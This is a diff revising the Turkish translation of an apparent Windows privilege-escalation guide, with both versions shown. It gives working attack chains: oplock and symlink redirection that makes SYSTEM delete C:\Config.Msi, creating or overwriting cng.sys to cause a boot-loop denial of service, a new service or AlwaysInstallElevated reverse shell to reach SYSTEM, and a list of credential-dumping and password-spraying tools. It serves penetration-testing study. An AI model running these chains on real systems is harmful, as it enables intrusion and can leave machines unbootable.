-- Privileged bir process `file1.txt` dosyasını silmeye çalıştığında oplock **yürütmeyi duraklatır**.
+2. 2\. adım: `file1.txt` üzerinde bir **oplock** ayarlama
+- Oplock, ayrıcalıklı bir işlem `file1.txt` dosyasını silmeye çalıştığında yürütmeyi **duraklatır** .
 
 ```c
 // pseudo-code
@@ -2466,84 +2467,84 @@ RequestOplock("C:\\temp\\folder1\\file1.txt");
 WaitForDeleteToTriggerOplock();
 ```
 
-3. Adım 3: SYSTEM sürecini tetikle (ör. `SilentCleanup`)
-- Bu süreç klasörleri (ör. `%TEMP%`) tarar ve içeriklerini silmeye çalışır.
-- `file1.txt` dosyasına ulaştığında **oplock tetiklenir** ve kontrolü callback'inize devreder.
+3. 3\. Adım: SYSTEM işlemini tetikleyin (ör. `SilentCleanup`)
+- Bu işlem klasörleri (ör. `%TEMP%`) tarar ve içeriklerini silmeye çalışır.
+- `file1.txt` dosyasına ulaştığında **oplock tetiklenir** ve denetimi geri çağrınıza devreder.
 
-4. Adım 4: Oplock callback içinde – silme işlemini yönlendir
+4. 4\. Adım: Oplock geri çağrısının içinde – silme işlemini yönlendirin
 
-- Seçenek A: `file1.txt` dosyasını başka bir yere taşı
-    - Bu, oplock'i bozmadan `folder1` klasörünü boşaltır.
-    - `file1.txt` dosyasını doğrudan silmeyin — bu, oplock'in vaktinden önce serbest bırakılmasına neden olur.
+- Seçenek A: `file1.txt` dosyasını başka bir yere taşıyın
+    - Bu, oplock'u bozmadan `folder1` klasörünü boşaltır.
+    - `file1.txt` dosyasını doğrudan silmeyin — bu, oplock'u vaktinden önce serbest bırakır.
 
-- Seçenek B: `folder1` klasörünü bir **junction**'a dönüştür:
+- Seçenek B: `folder1` klasörünü bir **junction**'a dönüştürün:
 
 ```bash
 # folder1 is now a junction to \RPC Control (non-filesystem namespace)
 mklink /J C:\temp\folder1 \\?\GLOBALROOT\RPC Control
 ```
 
-- Seçenek C: `\RPC Control` içinde bir **symlink** oluşturun:
+- Seçenek C: `\RPC Control` içinde bir **sembolik bağlantı** oluşturun:
 ```bash
 # Make file1.txt point to a sensitive folder stream
 CreateSymlink("\\RPC Control\\file1.txt", "C:\\Config.Msi::$INDEX_ALLOCATION")
 ```
 
-> Bu, klasör meta verilerini depolayan NTFS dahili akışını hedefler — bunu silmek klasörü siler.
+> Bu, klasör meta verilerini depolayan NTFS iç akışını hedefler — onu silmek klasörü siler.
 
-5. Step 5: Oplock'u bırakın
+5. 5\. Adım: Oplock'u serbest bırakın
 - SYSTEM işlemi devam eder ve `file1.txt` dosyasını silmeye çalışır.
-- Ancak şimdi, junction + symlink nedeniyle, aslında şunu silmektedir:
+- Ancak artık junction + sembolik bağlantı nedeniyle, aslında şunu siler:
 ```
 C:\Config.Msi::$INDEX_ALLOCATION
 ```
 
 **Sonuç**: `C:\Config.Msi`, SYSTEM tarafından silinir.
 
-### Rastgele Klasör Oluşturmadan Kalıcı DoS’a
+### <span class="translation-source-anchor" id="from-arbitrary-folder-create-to-permanent-dos"></span>İstenilen Klasör Oluşturmadan Kalıcı Hizmet Engellemeye
 
-**SYSTEM/admin olarak rastgele bir klasör oluşturmanıza** olanak tanıyan bir primitive’i exploit edin — **dosya yazamasanız** veya **zayıf izinler ayarlayamasanız** bile.
+**İstediğiniz bir klasörü SYSTEM/yönetici olarak oluşturmanıza** olanak tanıyan bir ilkelden yararlanın — **dosya yazamasanız** veya **zayıf izinler ayarlayamasanız** bile.
 
-**Kritik bir Windows driver’ının** adıyla bir **klasör** (dosya değil) oluşturun. Örneğin:
+**Önemli bir Windows sürücüsünün** adıyla bir **klasör** (dosya değil) oluşturun; örneğin:
 ```
 C:\Windows\System32\cng.sys
 ```
 
-- Bu yol normalde `cng.sys` kernel-mode driver'ına karşılık gelir.
-- **Önceden bir klasör olarak oluşturursanız**, Windows açılışta gerçek driver'ı yükleyemez.
-- Ardından Windows, açılış sırasında `cng.sys` dosyasını yüklemeye çalışır.
-- Klasörü görür, **gerçek driver'ı çözümlenemediği için bulamaz** ve **çöker veya açılışı durdurur**.
-- Harici müdahale (ör. açılış onarımı veya diske erişim) olmadan **yedek bir seçenek** ve **kurtarma olanağı yoktur**.
+- Bu yol normalde `cng.sys` çekirdek modu sürücüsüne karşılık gelir.
+- Bunu önceden **bir klasör olarak oluşturursanız**, Windows önyükleme sırasında gerçek sürücüyü yükleyemez.
+- Ardından Windows, önyükleme sırasında `cng.sys` dosyasını yüklemeye çalışır.
+- Klasörü görür, **gerçek sürücüyü çözümlendiremez** ve **çöker ya da önyüklemeyi durdurur**.
+- **Geri dönüş seçeneği** yoktur ve harici müdahale (ör. önyükleme onarımı veya diske erişim) olmadan **kurtarma** mümkün değildir.
 
-### Ayrıcalıklı log/yedekleme yollarından ve OM symlinks'ten rastgele dosya üzerine yazmaya / açılış DoS'una
+### <span class="translation-source-anchor" id="from-privileged-logbackup-paths--om-symlinks-to-arbitrary-file-overwrite--boot-dos"></span>Ayrıcalıklı günlük/yedekleme yollarından ve OM sembolik bağlantılarından istenilen dosyanın üzerine yazmaya / önyükleme hizmet engellemeye
 
-Bir **ayrıcalıklı service**, **yazılabilir bir config** dosyasından okunan bir yola log/export yazdığında, bu yolu **Object Manager symlinks + NTFS mount points** ile yönlendirerek ayrıcalıklı yazma işlemini rastgele bir dosyanın üzerine yazmaya dönüştürün (SeCreateSymbolicLinkPrivilege olmadan bile).<sup>[[15]](#references)</sup>
+Bir **ayrıcalıklı hizmet** , **yazılabilir bir yapılandırmadan** okuduğu bir yola günlükleri/dışa aktarımları yazdığında, ayrıcalıklı yazmayı istenilen dosyanın üzerine yazmaya dönüştürmek için bu yolu **Object Manager sembolik bağlantıları + NTFS bağlama noktaları** ile yönlendirin (SeCreateSymbolicLinkPrivilege olmadan **bile** ).<sup>[[15]](#references)</sup>
 
 **Gereksinimler**
-- Hedef yolu tutan config dosyasının saldırgan tarafından yazılabilir olması (ör. `%ProgramData%\...\.ini`).
-- `\RPC Control` konumuna bir mount point ve bir OM file symlink oluşturabilme (James Forshaw [symboliclink-testing-tools](https://github.com/googleprojectzero/symboliclink-testing-tools)).<sup>[[16]](#references)[[17]](#references)</sup>
-- Bu yola yazma yapan ayrıcalıklı bir işlem (log, export, rapor).
+- Hedef yolu saklayan yapılandırma dosyası saldırgan tarafından yazılabilir olmalıdır (örn. `%ProgramData%\...\.ini`).
+- `\RPC Control` konumuna bir bağlama noktası ve bir OM dosya sembolik bağlantısı oluşturabilme (James Forshaw [symboliclink-testing-tools](https://github.com/googleprojectzero/symboliclink-testing-tools)).<sup>[[16]](#references)[[17]](#references)</sup>
+- Bu yola yazma işlemi gerçekleştiren ayrıcalıklı bir işlem (günlük, dışa aktarma, rapor).
 
-**Örnek zincir**
-1. Ayrıcalıklı log hedefini bulmak için config dosyasını okuyun. Örneğin, `C:\ProgramData\ICONICS\IcoSetup64.ini` dosyasındaki `SMSLogFile=C:\users\iconics_user\AppData\Local\Temp\logs\log.txt`.
-2. Admin olmadan yolu yönlendirin:
+**Örnek saldırı zinciri**
+1. Ayrıcalıklı günlük hedefini kurtarmak için yapılandırma dosyasını okuyun; ör. `SMSLogFile=C:\users\iconics_user\AppData\Local\Temp\logs\log.txt` `C:\ProgramData\ICONICS\IcoSetup64.ini` içinde.
+2. Yolu yönetici yetkisi olmadan yönlendirin:
 ```cmd
 mkdir C:\users\iconics_user\AppData\Local\Temp\logs
 CreateMountPoint C:\users\iconics_user\AppData\Local\Temp\logs \RPC Control
 CreateSymlink "\\RPC Control\\log.txt" "\\??\\C:\\Windows\\System32\\cng.sys"
 ```
-3. Ayrıcalıklı bileşenin logu yazmasını bekleyin (ör. yöneticinin “test SMS’i gönder” işlemini başlatması). Yazma işlemi artık `C:\Windows\System32\cng.sys` konumuna yapılır.
-4. Bozulmayı doğrulamak için üzerine yazılan hedefi inceleyin (hex/PE parser); yeniden başlatma, Windows’un değiştirilmiş driver yolunu yüklemesini zorlar → **boot loop DoS**. Bu yöntem, ayrıcalıklı bir service’in yazma amacıyla açacağı korumalı herhangi bir dosyaya da uygulanabilir.
+3. Ayrıcalıklı bileşenin günlüğe yazmasını bekleyin (örn. yönetici "test SMS'i gönder" işlemini tetikler). Yazma işlemi artık `C:\Windows\System32\cng.sys` konumuna yapılır.
+4. Üzerine yazılan hedefi (hex/PE ayrıştırıcısı kullanarak) inceleyip bozulmayı doğrulayın; yeniden başlatma, Windows'un değiştirilmiş sürücü yolunu yüklemesini zorlar → **önyükleme döngüsü DoS'u**. Bu yöntem, ayrıcalıklı bir hizmetin yazmak üzere açacağı korumalı herhangi bir dosyaya da uygulanabilir.
 
-> `cng.sys` normalde `C:\Windows\System32\drivers\cng.sys` konumundan yüklenir; ancak `C:\Windows\System32\cng.sys` konumunda bir kopyası varsa önce bu kopya denenebilir. Bu da bozuk veriler için güvenilir bir DoS hedefi oluşturur.
+> `cng.sys` normalde `C:\Windows\System32\drivers\cng.sys` konumundan yüklenir; ancak `C:\Windows\System32\cng.sys` konumunda bir kopyası varsa önce oradan yüklenmesi denenebilir. Bu da bozuk verileri güvenilir bir DoS hedefi hâline getirir.
 
 
 
-## **High Integrity'den SYSTEM'e**
+## <span class="translation-source-anchor" id="from-high-integrity-to-system"></span>**Yüksek Bütünlük'ten Sistem'e**
 
-### **Yeni service**
+### <span class="translation-source-anchor" id="new-service"></span>**Yeni hizmet**
 
-Zaten High Integrity düzeyinde bir process çalıştırıyorsanız, **SYSTEM'e giden yol** yeni bir service **oluşturup çalıştırmakla** kolay olabilir:
+Zaten Yüksek Bütünlük düzeyinde bir işlem çalıştırıyorsanız, **SYSTEM'e giden yol** kolay olabilir: yalnızca **yeni bir hizmet oluşturup çalıştırmanız** yeterlidir:
 
 ```
 sc create newservicename binPath= "C:\windows\system32\notepad.exe"
@@ -2551,89 +2552,89 @@ sc start newservicename
 ```
 
 > [!TIP]
-> Bir service binary oluştururken bunun geçerli bir service olduğundan veya gerekli işlemleri hızlıca gerçekleştirdiğinden emin olun; geçerli bir service değilse 20 saniye içinde sonlandırılır.
+> Hizmet ikilisini oluştururken geçerli bir hizmet olduğundan veya ikilinin gerekli işlemleri hızlıca gerçekleştirdiğinden emin olun; geçerli bir hizmet değilse 20 saniye içinde sonlandırılır.
 
 ### AlwaysInstallElevated
 
-High Integrity process içinden **AlwaysInstallElevated registry girdilerini etkinleştirmeyi** ve bir _**.msi**_ wrapper kullanarak bir reverse shell **kurmayı** deneyebilirsiniz.\
-[İlgili registry anahtarları ve _.msi_ paketinin nasıl kurulacağı hakkında daha fazla bilgi burada.](#alwaysinstallelevated)
+Yüksek Bütünlük düzeyindeki bir işlemden **AlwaysInstallElevated kayıt defteri girdilerini etkinleştirmeyi** deneyebilir ve bir ters kabuk yükünü _**.msi**_ sarmalayıcı kullanarak **kurabilirsiniz** .\
+[İlgili kayıt defteri anahtarları ve bir _.msi_ paketinin nasıl yükleneceği hakkında daha fazla bilgi burada.](#alwaysinstallelevated)
 
-### High + SeImpersonate privilege ile System'e
+### <span class="translation-source-anchor" id="high--seimpersonate-privilege-to-system"></span>Yüksek Bütünlük + SeImpersonate ayrıcalığından Sistem'e
 
-**Kodu** [**burada bulabilirsiniz**](seimpersonate-from-high-to-system.md)**.**
+**Kodu** [**burada bulabilirsiniz**](seimpersonate-from-high-to-system.md).
 
-### SeDebug + SeImpersonate'ten Full Token privileges'a
+### <span class="translation-source-anchor" id="from-sedebug--seimpersonate-to-full-token-privileges"></span>SeDebug + SeImpersonate'ten tam belirteç ayrıcalıklarına
 
-Bu token privileges'a sahipseniz (muhtemelen bunu zaten High Integrity olan bir process'te bulursunuz), SeDebug privilege'ini kullanarak **neredeyse tüm process'leri** (korumalı process'ler hariç) **açabilir**, process'in **token'ını kopyalayabilir** ve bu token'la **istediğiniz bir process'i oluşturabilirsiniz**.\
-Bu teknik genellikle **tüm token privileges'larına sahip SYSTEM olarak çalışan bir process seçmek** için kullanılır (_evet, tüm token privileges'larına sahip olmayan SYSTEM process'leri bulabilirsiniz_).\
-**Önerilen tekniği uygulayan bir** [**kod örneğini burada bulabilirsiniz**](sedebug-+-seimpersonate-copy-token.md)**.**
+Bu belirteç ayrıcalıklarına sahipseniz (muhtemelen bunu zaten Yüksek Bütünlük düzeyinde çalışan bir işlemde bulursunuz), SeDebug ayrıcalığıyla (korumalı işlemler hariç) **neredeyse tüm işlemleri açabilir** , işlemin **belirteç kopyasını** alabilir ve bu belirteçle **istediğiniz bir işlemi oluşturabilirsiniz**.\
+Bu teknik kullanılırken genellikle **tüm belirteç ayrıcalıklarına sahip SYSTEM hesabıyla çalışan herhangi bir işlem seçilir** (_evet, tüm belirteç ayrıcalıklarına sahip olmayan SYSTEM işlemleri de bulabilirsiniz_).\
+**Önerilen tekniği uygulayan bir kod** [**örneğini burada bulabilirsiniz**](sedebug-+-seimpersonate-copy-token.md).
 
-### **Named Pipes**
+### <span class="translation-source-anchor" id="named-pipes"></span>**Adlandırılmış Kanallar**
 
-Bu teknik, `getsystem` içinde yükseltme yapmak için meterpreter tarafından kullanılır. Teknik, **bir pipe oluşturup ardından bu pipe'a yazması için bir service oluşturmayı/kötüye kullanmayı** içerir. Daha sonra, **`SeImpersonate`** privilege'ini kullanarak pipe'ı oluşturan **server**, pipe client'ının (service'in) token'ını **impersonate** edebilir ve SYSTEM privileges elde edebilir.\
-[**Name pipe'lar hakkında daha fazla bilgi edinmek istiyorsanız bunu okuyun**](#named-pipe-client-impersonation).\
-[**Name pipe kullanarak High Integrity'den System'e nasıl geçileceğine dair bir örnek okumak istiyorsanız bunu okuyun**](from-high-integrity-to-system-with-name-pipes.md).
+Meterpreter, `getsystem` içinde yükseltme yapmak için bu tekniği kullanır. Bu teknik, **bir kanal oluşturup ardından bu kanala yazmak için bir hizmet oluşturmayı/kötüye kullanmayı** içerir. Ardından, **`SeImpersonate`** ayrıcalığını kullanarak kanalı oluşturan **sunucu** , kanal istemcisinin (hizmetin) **belirteci taklit edebilir** ve SYSTEM ayrıcalıkları elde edebilir.\
+İsterseniz [**adlandırılmış kanallar hakkında daha fazla bilgi edinmek için bunu okuyun**](#named-pipe-client-impersonation).\
+Adlandırılmış kanalları kullanarak yüksek bütünlük düzeyinden System'e nasıl geçileceğine dair bir örnek okumak istiyorsanız, [**bunu okuyun**](from-high-integrity-to-system-with-name-pipes.md).
 
-### Dll Hijacking
+### <span class="translation-source-anchor" id="dll-hijacking"></span>DLL Ele Geçirme
 
-**SYSTEM olarak çalışan** bir **process** tarafından **yüklenen** bir dll'yi **hijack** edebilirseniz, o process'in permissions'larıyla istediğiniz kodu çalıştırabilirsiniz. Bu nedenle Dll Hijacking bu tür bir privilege escalation için de kullanışlıdır. Ayrıca, dll'leri yüklemek için kullanılan klasörlerde **write permissions** olacağından, bunu **High Integrity process içinden gerçekleştirmek çok daha kolaydır**.\
-**Dll hijacking hakkında daha fazla bilgiye** [**buradan ulaşabilirsiniz**](dll-hijacking/index.html)**.**
+**İşlem** tarafından **yüklenen** bir DLL'yi **ele geçirmeyi** başarırsanız, bu işlem **SYSTEM** olarak çalışıyorsa bu izinlerle rastgele kod çalıştırabilirsiniz. Bu nedenle DLL ele geçirme, bu tür ayrıcalık yükseltmeleri için de kullanışlıdır; ayrıca, **yüksek bütünlük düzeyindeki bir işlemden gerçekleştirilmesi çok daha kolaydır** , çünkü DLL yüklemek için kullanılan klasörlerde **yazma izinleri** bulunur.\
+**DLL ele geçirme hakkında daha fazla bilgiyi** [**burada bulabilirsiniz**](dll-hijacking/index.html).
 
-### **Administrator veya Network Service'ten System'e**
+### <span class="translation-source-anchor" id="from-administrator-or-network-service-to-system"></span>**Yönetici veya Ağ Hizmeti'nden System'e**
 
 - [https://github.com/sailay1996/RpcSsImpersonator](https://github.com/sailay1996/RpcSsImpersonator)
 - [https://decoder.cloud/2020/05/04/from-network-service-to-system/](https://decoder.cloud/2020/05/04/from-network-service-to-system/)
 - [https://github.com/decoder-it/NetworkServiceExploit](https://github.com/decoder-it/NetworkServiceExploit)
 
-### LOCAL SERVICE veya NETWORK SERVICE'ten full privs'a
+### <span class="translation-source-anchor" id="from-local-service-or-network-service-to-full-privs"></span>LOCAL SERVICE veya NETWORK SERVICE'den tam ayrıcalıklara
 
-**Okuyun:** [**https://github.com/itm4n/FullPowers**](https://github.com/itm4n/FullPowers)
+**Oku:** [**https://github.com/itm4n/FullPowers**](https://github.com/itm4n/FullPowers)
 
-## Daha fazla yardım
+## <span class="translation-source-anchor" id="more-help"></span>Daha fazla yardım
 
-[Static impacket binaries](https://github.com/ropnop/impacket_static_binaries)
+[Sabit impacket ikilileri](https://github.com/ropnop/impacket_static_binaries)
 
-## Kullanışlı araçlar
+## <span class="translation-source-anchor" id="useful-tools"></span>Kullanışlı araçlar
 
-**Windows local privilege escalation vektörlerini aramak için en iyi araç:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
+**Windows'ta yerel ayrıcalık yükseltme vektörlerini aramak için en iyi araç:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
 
 **PS**
 
 [**PrivescCheck**](https://github.com/itm4n/PrivescCheck)\
-[**PowerSploit-Privesc(PowerUP)**](https://github.com/PowerShellMafia/PowerSploit) **-- Misconfiguration'ları ve hassas dosyaları kontrol eder (**[**buradan kontrol edin**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**). Tespit edildi.**\
-[**JAWS**](https://github.com/411Hall/JAWS) **-- Olası misconfiguration'ları kontrol eder ve bilgi toplar (**[**buradan kontrol edin**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**).**\
-[**privesc** ](https://github.com/enjoiz/Privesc)**-- Misconfiguration'ları kontrol eder**\
-[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) **-- Kaydedilmiş PuTTY, WinSCP, SuperPuTTY, FileZilla ve RDP oturum bilgilerini çıkarır. Yerel kullanımda -Thorough seçeneğini kullanın.**\
-[**Invoke-WCMDump**](https://github.com/peewpw/Invoke-WCMDump) **-- Credential Manager'dan credentials çıkarır. Tespit edildi.**\
-[**DomainPasswordSpray**](https://github.com/dafthack/DomainPasswordSpray) **-- Toplanan parolaları domain genelinde spray eder**\
-[**Inveigh**](https://github.com/Kevin-Robertson/Inveigh) **-- Inveigh, PowerShell tabanlı bir ADIDNS/LLMNR/mDNS spoofing ve man-in-the-middle aracıdır.**\
-[**WindowsEnum**](https://github.com/absolomb/WindowsEnum/blob/master/WindowsEnum.ps1) **-- Temel Windows privesc enumeration**\
-[~~**Sherlock**~~](https://github.com/rasta-mouse/Sherlock) **~~**~~ -- Bilinen privesc zafiyetlerini arar (Watson nedeniyle KULLANIMDAN KALDIRILDI)\
-[~~**WINspect**~~](https://github.com/A-mIn3/WINspect) -- Yerel kontroller **(Admin hakları gerekir)**
+[**PowerSploit-Privesc(PowerUP)**](https://github.com/PowerShellMafia/PowerSploit) **-- Yanlış yapılandırmaları ve hassas dosyaları denetler (**[**buraya bakın**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**). Tespit edildi.**\
+[**JAWS**](https://github.com/411Hall/JAWS) **-- Olası yanlış yapılandırmaları denetler ve bilgi toplar (**[**buraya bakın**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**).**\
+[**privesc** ](https://github.com/enjoiz/Privesc)**-- Yanlış yapılandırmaları denetler**\
+[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) **-- PuTTY, WinSCP, SuperPuTTY, FileZilla ve RDP'de kaydedilmiş oturum bilgilerini çıkarır. Yerel makinede -Thorough kullanın.**\
+[**Invoke-WCMDump**](https://github.com/peewpw/Invoke-WCMDump) **-- Kimlik Bilgisi Yöneticisi'ndeki kimlik bilgilerini çıkarır. Tespit edildi.**\
+[**DomainPasswordSpray**](https://github.com/dafthack/DomainPasswordSpray) **-- Toplanan parolaları etki alanında dene**\
+[**Inveigh**](https://github.com/Kevin-Robertson/Inveigh) **-- Inveigh, PowerShell için bir ADIDNS/LLMNR/mDNS sahtekârlığı ve ortadaki adam aracıdır.**\
+[**WindowsEnum**](https://github.com/absolomb/WindowsEnum/blob/master/WindowsEnum.ps1) **-- Temel Windows ayrıcalık yükseltme numaralandırması**\
+[~~**Sherlock**~~](https://github.com/rasta-mouse/Sherlock) **~~**~~ -- Bilinen ayrıcalık yükseltme açıklarını ara bilinen ayrıcalık yükseltme açıkları (Watson nedeniyle KULLANIMDAN KALDIRILDI)\
+[~~**WINspect**~~](https://github.com/A-mIn3/WINspect) -- Yerel denetimler **(Yönetici hakları gerekir)**
 
-**Exe**
+**Çalıştırılabilir**
 
-[**Watson**](https://github.com/rasta-mouse/Watson) -- Bilinen privesc zafiyetlerini arar (VisualStudio kullanılarak derlenmesi gerekir) ([**önceden derlenmiş**](https://github.com/carlospolop/winPE/tree/master/binaries/watson))\
-[**SeatBelt**](https://github.com/GhostPack/Seatbelt) -- Misconfiguration'ları aramak için host üzerinde enumeration yapar (privesc aracından çok bilgi toplama aracıdır) (derlenmesi gerekir) **(**[**önceden derlenmiş**](https://github.com/carlospolop/winPE/tree/master/binaries/seatbelt)**)**\
-[**LaZagne**](https://github.com/AlessandroZ/LaZagne) **-- Pek çok yazılımdan credentials çıkarır (github'da önceden derlenmiş exe bulunur)**\
-[**SharpUP**](https://github.com/GhostPack/SharpUp) **-- PowerUp'ın C# diline port edilmiş sürümü**\
-[~~**Beroot**~~](https://github.com/AlessandroZ/BeRoot) **~~**~~ -- Misconfiguration'ları kontrol eder (github'da önceden derlenmiş executable bulunur). Önerilmez. Win10'da iyi çalışmaz.\
-[~~**Windows-Privesc-Check**~~](https://github.com/pentestmonkey/windows-privesc-check) -- Olası misconfiguration'ları kontrol eder (python'dan exe). Önerilmez. Win10'da iyi çalışmaz.
+[**Watson**](https://github.com/rasta-mouse/Watson) -- Bilinen ayrıcalık yükseltme açıklarını arar (VisualStudio kullanılarak derlenmesi gerekir) ([**önceden derlenmiş**](https://github.com/carlospolop/winPE/tree/master/binaries/watson))\
+[**SeatBelt**](https://github.com/GhostPack/Seatbelt) -- Yanlış yapılandırmaları bulmak için ana bilgisayarı tarar (ayrıcalık yükseltme aracından çok bilgi toplama aracıdır) (derlenmesi gerekir) **(**[**önceden derlenmiş**](https://github.com/carlospolop/winPE/tree/master/binaries/seatbelt)**)**\
+[**LaZagne**](https://github.com/AlessandroZ/LaZagne) **-- Çok sayıda yazılımdan kimlik bilgilerini çıkarır (GitHub'da önceden derlenmiş exe)**\
+[**SharpUP**](https://github.com/GhostPack/SharpUp) **-- PowerUp'ın C# diline aktarılmış sürümü**\
+[~~**Beroot**~~](https://github.com/AlessandroZ/BeRoot) **~~**~~ -- Yanlış yapılandırmaları denetler (GitHub'da önceden derlenmiş yürütülebilir dosya). Önerilmez. Win10'da iyi çalışmıyor.\
+[~~**Windows-Privesc-Check**~~](https://github.com/pentestmonkey/windows-privesc-check) -- Olası yanlış yapılandırmaları denetler (Python'dan exe). Önerilmez. Win10'da iyi çalışmıyor.
 
-**Bat**
+**Toplu iş**
 
-[**winPEASbat** ](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)-- Bu gönderiye dayanarak oluşturulmuş araç (düzgün çalışması için accesschk gerekmez, ancak kullanabilir).
+[**winPEASbat** ](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)-- Bu gönderide anlatılanlara dayanarak oluşturulmuş araçtır (düzgün çalışması için accesschk gerekmez ancak kullanabilir).
 
-**Local**
+**Yerel**
 
-[**Windows-Exploit-Suggester**](https://github.com/GDSSecurity/Windows-Exploit-Suggester) -- **systeminfo** çıktısını okur ve çalışan exploit'leri önerir (yerel python)\
-[**Windows Exploit Suggester Next Generation**](https://github.com/bitsadmin/wesng) -- **systeminfo** çıktısını okur ve çalışan exploit'leri önerir (yerel Python)
+[**Windows-Exploit-Suggester**](https://github.com/GDSSecurity/Windows-Exploit-Suggester) -- **systeminfo** çıktısını okur ve çalışan açıklardan yararlanma kodlarını önerir (yerel Python)\
+[**Windows Exploit Suggester Next Generation**](https://github.com/bitsadmin/wesng) -- **systeminfo** çıktısını okur ve çalışan açıklardan yararlanma kodlarını önerir (yerel Python)
 
 **Meterpreter**
 
 _multi/recon/local_exploit_suggestor_
 
-Projeyi doğru .NET sürümünü kullanarak derlemeniz gerekir ([buna bakın](https://rastamouse.me/2018/09/a-lesson-in-.net-framework-versions/)). Hedef host'ta yüklü .NET sürümünü görmek için şunu çalıştırabilirsiniz:
+Projeyi doğru .NET sürümünü kullanarak derlemeniz gerekir ([buraya bakın](https://rastamouse.me/2018/09/a-lesson-in-.net-framework-versions/)). Kurban ana bilgisayarda yüklü .NET sürümünü görmek için şunu çalıştırabilirsiniz:
 
 ```
 C:\Windows\microsoft.net\framework\v4.0.30319\MSBuild.exe -version #Compile the code with the version given in "Build Engine version" line
@@ -2645,48 +2646,48 @@ C:\Windows\microsoft.net\framework\v4.0.30319\MSBuild.exe -version #Compile the 
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [Windows Privilege Escalation Temelleri](http://www.fuzzysecurity.com/tutorials/16.html)
-- [2] [Zayıf klasör izinlerinden yararlanarak yetki yükseltme](http://www.greyhathacker.net/?p=738)
-- [3] [Windows Privilege Escalation - bir başvuru kılavuzu](http://it-ovid.blogspot.com/2012/02/windows-privilege-escalation.html)
-- [4] [lpeworkshop - Windows / Linux Local Privilege Escalation Atölyesi](https://github.com/sagishahar/lpeworkshop)
-- [5] [DerbyCon 3.0 - Windows Saldırıları: AT yeni siyah (Rob Fuller & Chris Gates)](https://www.youtube.com/watch?v=_8xJaaQlpBo)
-- [6] [Privilege Escalation - Windows - Eksiksiz OSCP Rehberi](https://sushant747.gitbooks.io/total-oscp-guide/privilege_escalation_windows.html)
-- [7] [Windows - Privilege Escalation - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20Privilege%20Escalation.md)
-- [8] [Windows Privilege Escalation Rehberi](https://www.absolomb.com/2018-01-26-Windows-Privilege-Escalation-Guide/)
-- [9] [Windows-Privilege-Escalation kontrol listesi](https://github.com/netbiosX/Checklists/blob/master/Windows-Privilege-Escalation.md)
-- [10] [Windows-Privilege-Escalation](https://github.com/frizb/Windows-Privilege-Escalation)
-- [11] [Pentester'lar için Windows Privilege Escalation Yöntemleri](https://pentest.blog/windows-privilege-escalation-methods-for-pentesters/)
-- [12] [0xdf – HTB/VulnLab JobTwo: SMTP üzerinden Word VBA macro phishing → hMailServer kimlik bilgilerini çözme → SYSTEM için Veeam CVE-2023-27532](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
-- [13] [HTB Reaper: Format-string leak + stack BOF → VirtualAlloc ROP (RCE) ve kernel token hırsızlığı](https://0xdf.gitlab.io/2025/08/26/htb-reaper.html)
-- [14] [Check Point Research – Silver Fox'un Peşinde: Kernel Gölgelerinde Kedi Fare Oyunu](https://research.checkpoint.com/2025/silver-fox-apt-vulnerable-drivers/)
+- [1] [Windows Ayrıcalık Yükseltmenin Temelleri](http://www.fuzzysecurity.com/tutorials/16.html)
+- [2] [Zayıf klasör izinlerinden yararlanarak ayrıcalıkları yükseltme](http://www.greyhathacker.net/?p=738)
+- [3] [Windows'ta Ayrıcalık Yükseltme - Kısa Başvuru Kılavuzu](http://it-ovid.blogspot.com/2012/02/windows-privilege-escalation.html)
+- [4] [lpeworkshop - Windows / Linux Yerel Ayrıcalık Yükseltme Atölyesi](https://github.com/sagishahar/lpeworkshop)
+- [5] [DerbyCon 3.0 - Windows Saldırıları: AT yeni siyah (Rob Fuller ve Chris Gates)](https://www.youtube.com/watch?v=_8xJaaQlpBo)
+- [6] [Ayrıcalık Yükseltme - Windows - Eksiksiz OSCP Rehberi](https://sushant747.gitbooks.io/total-oscp-guide/privilege_escalation_windows.html)
+- [7] [Windows - Ayrıcalık Yükseltme - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20Privilege%20Escalation.md)
+- [8] [Windows Ayrıcalık Yükseltme Rehberi](https://www.absolomb.com/2018-01-26-Windows-Privilege-Escalation-Guide/)
+- [9] [Windows-Ayrıcalık-Yükseltme kontrol listesi](https://github.com/netbiosX/Checklists/blob/master/Windows-Privilege-Escalation.md)
+- [10] [Windows-Ayrıcalık-Yükseltme](https://github.com/frizb/Windows-Privilege-Escalation)
+- [11] [Sızma Testi Uzmanları için Windows Ayrıcalık Yükseltme Yöntemleri](https://pentest.blog/windows-privilege-escalation-methods-for-pentesters/)
+- [12] [0xdf – HTB/VulnLab JobTwo: SMTP üzerinden Word VBA makrosuyla kimlik avı → hMailServer kimlik bilgilerinin şifresini çözme → SYSTEM için Veeam CVE-2023-27532](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
+- [13] [HTB Reaper: Biçim dizgesi sızıntısı + yığın BOF → VirtualAlloc ROP (RCE) ve çekirdek belirteci hırsızlığı](https://0xdf.gitlab.io/2025/08/26/htb-reaper.html)
+- [14] [Check Point Research – Gümüş Tilkinin Peşinde: Çekirdek Gölgelerinde Kedi Fare Oyunu](https://research.checkpoint.com/2025/silver-fox-apt-vulnerable-drivers/)
 - [15] [Unit 42 – Bir SCADA Sisteminde Bulunan Ayrıcalıklı Dosya Sistemi Güvenlik Açığı](https://unit42.paloaltonetworks.com/iconics-suite-cve-2025-0921/)
